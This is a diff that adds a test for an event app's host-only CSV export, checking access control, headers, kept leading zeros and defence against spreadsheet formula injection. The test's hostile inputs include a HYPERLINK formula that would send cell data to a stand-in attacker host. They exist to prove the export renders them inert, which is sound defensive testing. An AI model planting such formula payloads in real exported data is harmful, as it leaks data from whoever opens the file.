@@ -512,6 +512,43 @@ describe('host controls', () => {
     assert.equal((await ev.host.get(`/api/${ev.id}/host/lock`)).status, 404, 'commands are POST only');
   });
 
+  test('the spreadsheet export: host only, safe against formula injection, leading zeros kept', async () => {
+    const ev = await newEvent();
+    const a = await newPhone(ev);
+    const b = await newPhone(ev);
+    await registerAs(ev, a, '=HYPERLINK("http://evil.example/?"&A2,"click")', '00002991');
+    await registerAs(ev, b, '+1+1 Priya', '00000042', 'CSSR');
+
+    // Only the host may download it.
+    const people = `/api/${ev.id}/host/export?format=csv&sheet=people`;
+    assert.equal((await client(w.base).get(people)).status, 401);
+    assert.equal((await ev.screen.get(people)).status, 401, 'the projector cannot download it');
+    assert.equal((await a.get(people)).status, 401, 'a phone cannot download it');
+
+    const r = await ev.host.get(people);
+    assert.equal(r.status, 200);
+    assert.equal(r.headers.get('content-type'), 'text/csv; charset=utf-8');
+    assert.match(r.headers.get('content-disposition'), new RegExp(`attachment; filename="wheel-of-who-${ev.id}-people\\.csv"`));
+    assert.equal(r.headers.get('cache-control'), 'no-store');
+    assert.equal(r.headers.get('x-content-type-options'), 'nosniff');
+    // (fetch's text() strips a byte order mark when decoding, so look at the raw bytes.)
+    const raw = new Uint8Array(await (await fetch(w.base + people, { headers: { Cookie: ev.host.jar.header() } })).arrayBuffer());
+    assert.deepEqual([...raw.slice(0, 3)], [0xef, 0xbb, 0xbf], 'a byte order mark, so Excel reads it as UTF-8');
+    assert.ok(r.text.includes('"=""00002991"""'), 'the ID is a formula that yields text, so the zeros survive');
+    assert.ok(r.text.includes('"=""00000042"""'));
+    // The hostile names are inert: they begin with an apostrophe inside quotes, never with a live "=" or "+".
+    assert.ok(r.text.includes(`"'=HYPERLINK(""http://evil.example/?""&A2,""click"")"`), r.text);
+    assert.ok(r.text.includes(`"'+1+1 Priya"`));
+    assert.ok(!/(^|,)"[=+\-@]/.test(r.text.replace(/"=""[0-9]{8}"""/g, '')), 'no cell begins with a live formula character');
+
+    const draws = await ev.host.get(`/api/${ev.id}/host/export?format=csv&sheet=draws`);
+    assert.equal(draws.status, 200);
+    assert.match(draws.headers.get('content-disposition'), /-draws\.csv/);
+    assert.equal((await ev.host.get(`/api/${ev.id}/host/export?format=csv&sheet=secrets`)).status, 400);
+    assert.equal((await ev.host.get(`/api/${ev.id}/host/export?format=xml`)).status, 400);
+    assert.equal((await ev.host.get(`/api/${ev.id}/host/export`)).json.event.entries.length, 2, 'the JSON export is unchanged');
+  });
+
   test('purge needs a typed confirmation, wipes everything, and closes the event', async () => {
     const ev = await newEvent();
     const p = await newPhone(ev);
